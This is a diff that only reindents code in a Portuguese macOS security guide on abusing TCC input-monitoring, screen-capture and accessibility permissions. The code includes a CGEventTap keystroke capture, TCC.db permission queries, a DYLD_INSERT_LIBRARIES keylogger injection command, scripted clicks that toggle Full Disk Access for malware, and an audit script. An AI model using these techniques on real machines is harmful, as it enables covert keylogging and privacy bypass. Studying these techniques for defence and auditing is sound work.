@@ -31,33 +31,33 @@ O macOS usa a API **`CGEventTap`** para permitir que processos interceptem event
 CGEventMask mask = CGEventMaskBit(kCGEventKeyDown) | CGEventMaskBit(kCGEventFlagsChanged);
 
 CFMachPortRef tap = CGEventTapCreate(
-kCGSessionEventTap,        // Tap at the session level (all apps)
-kCGHeadInsertEventTap,     // Insert before the event reaches the app
-kCGEventTapOptionListenOnly, // Listen only (don't modify events)
-mask,
-eventCallback,             // Callback receives every matching event
-NULL
+    kCGSessionEventTap,        // Tap at the session level (all apps)
+    kCGHeadInsertEventTap,     // Insert before the event reaches the app
+    kCGEventTapOptionListenOnly, // Listen only (don't modify events)
+    mask,
+    eventCallback,             // Callback receives every matching event
+    NULL
 );
 
 // The callback receives every keyDown in the entire session:
 CGEventRef eventCallback(CGEventTapProxy proxy, CGEventType type,
-CGEventRef event, void *userInfo) {
-UniChar chars[4];
-UniCharCount len;
-CGEventKeyboardGetUnicodeString(event, 4, &len, chars);
-// chars now contains what the user typed
-return event;
+                         CGEventRef event, void *userInfo) {
+    UniChar chars[4];
+    UniCharCount len;
+    CGEventKeyboardGetUnicodeString(event, 4, &len, chars);
+    // chars now contains what the user typed
+    return event;
 }
 ```
 ### Encontrando binários com entitlements
 ```bash
 # Find processes with input monitoring TCC grants
 sqlite3 ~/Library/Application\ Support/com.apple.TCC/TCC.db \
-"SELECT client, auth_value FROM access WHERE service='kTCCServiceListenEvent';"
+  "SELECT client, auth_value FROM access WHERE service='kTCCServiceListenEvent';"
 
 # System-level grants
 sudo sqlite3 /Library/Application\ Support/com.apple.TCC/TCC.db \
-"SELECT client, auth_value FROM access WHERE service='kTCCServiceListenEvent';"
+  "SELECT client, auth_value FROM access WHERE service='kTCCServiceListenEvent';"
 ```
 ### Attack: Keylogging via Code Injection
 
@@ -65,7 +65,7 @@ Se um binário com a permissão ListenEvent também tiver **validação de bibli
 ```bash
 # Check if the target allows code injection
 codesign -d --entitlements - /path/to/input-monitor-app 2>&1 | \
-grep -E "allow-dyld|disable-library-validation"
+  grep -E "allow-dyld|disable-library-validation"
 
 # If both are present, inject a keylogger dylib:
 DYLD_INSERT_LIBRARIES=/tmp/keylogger.dylib /path/to/input-monitor-app
@@ -99,8 +99,8 @@ CGEventPost(kCGSessionEventTap, keyUp);
 
 // Inject a mouse click at coordinates
 CGEventRef click = CGEventCreateMouseEvent(NULL, kCGEventLeftMouseDown,
-CGPointMake(100, 200),
-kCGMouseButtonLeft);
+                                           CGPointMake(100, 200),
+                                           kCGMouseButtonLeft);
 CGEventPost(kCGSessionEventTap, click);
 ```
 ### Ataque: Aprovação Automatizada de Prompts do TCC
@@ -126,10 +126,10 @@ A permissão de captura de tela permite ler o buffer de exibição usando:
 ```objc
 // Capture the entire main display
 CGImageRef screenshot = CGWindowListCreateImage(
-CGRectInfinite,
-kCGWindowListOptionOnScreenOnly,
-kCGNullWindowID,
-kCGWindowImageDefault
+    CGRectInfinite,
+    kCGWindowListOptionOnScreenOnly,
+    kCGNullWindowID,
+    kCGWindowImageDefault
 );
 // screenshot contains everything visible on screen
 ```
@@ -137,7 +137,7 @@ kCGWindowImageDefault
 ```bash
 # TCC database query
 sqlite3 ~/Library/Application\ Support/com.apple.TCC/TCC.db \
-"SELECT client, auth_value FROM access WHERE service='kTCCServiceScreenCapture';"
+  "SELECT client, auth_value FROM access WHERE service='kTCCServiceScreenCapture';"
 
 # Using the scanner
 sqlite3 /tmp/executables.db "
@@ -203,15 +203,15 @@ O abuso mais perigoso da acessibilidade é **navegar pelas Configurações do Si
 # Navigate to Privacy & Security > Full Disk Access
 osascript -e '
 tell application "System Settings"
-activate
-delay 1
+    activate
+    delay 1
 end tell
 tell application "System Events"
-tell process "System Settings"
--- Navigate to Privacy & Security
--- Click the lock to authenticate
--- Toggle on Full Disk Access for the malware
-end tell
+    tell process "System Settings"
+        -- Navigate to Privacy & Security
+        -- Click the lock to authenticate
+        -- Toggle on Full Disk Access for the malware
+    end tell
 end tell'
 ```
 ### Ataque: Cross-Application Data Scraping
@@ -230,9 +230,9 @@ osascript -e 'tell application "System Events" to get value of every text field 
 # Click a specific UI element
 osascript -e '
 tell application "System Events"
-tell process "Finder"
-click button "Allow" of window 1
-end tell
+    tell process "Finder"
+        click button "Allow" of window 1
+    end tell
 end tell'
 
 # Type text into focused field
@@ -277,18 +277,18 @@ osascript -e 'tell application "System Events" to key code 36' -- Press Enter
 echo "=== TCC Input/Screen/Accessibility Audit ==="
 
 for db in "$HOME/Library/Application Support/com.apple.TCC/TCC.db" "/Library/Application Support/com.apple.TCC/TCC.db"; do
-echo -e "\n[*] Database: $db"
-for svc in kTCCServiceListenEvent kTCCServicePostEvent kTCCServiceScreenCapture kTCCServiceAccessibility; do
-echo "  $svc:"
-sqlite3 "$db" "SELECT '    ' || client || ' (auth=' || auth_value || ')' FROM access WHERE service='$svc' AND auth_value=2;" 2>/dev/null
-done
+  echo -e "\n[*] Database: $db"
+  for svc in kTCCServiceListenEvent kTCCServicePostEvent kTCCServiceScreenCapture kTCCServiceAccessibility; do
+    echo "  $svc:"
+    sqlite3 "$db" "SELECT '    ' || client || ' (auth=' || auth_value || ')' FROM access WHERE service='$svc' AND auth_value=2;" 2>/dev/null
+  done
 done
 
 echo -e "\n[*] Processes with injectable + input monitoring:"
 sqlite3 /tmp/executables.db "
 SELECT path FROM executables
 WHERE tccPermsStr LIKE '%kTCCServiceListenEvent%'
-AND (noLibVal=1 OR allowDyldEnv=1);" 2>/dev/null
+  AND (noLibVal=1 OR allowDyldEnv=1);" 2>/dev/null
 ```
 ## <span class="translation-source-anchor" id="references"></span>Referências
 
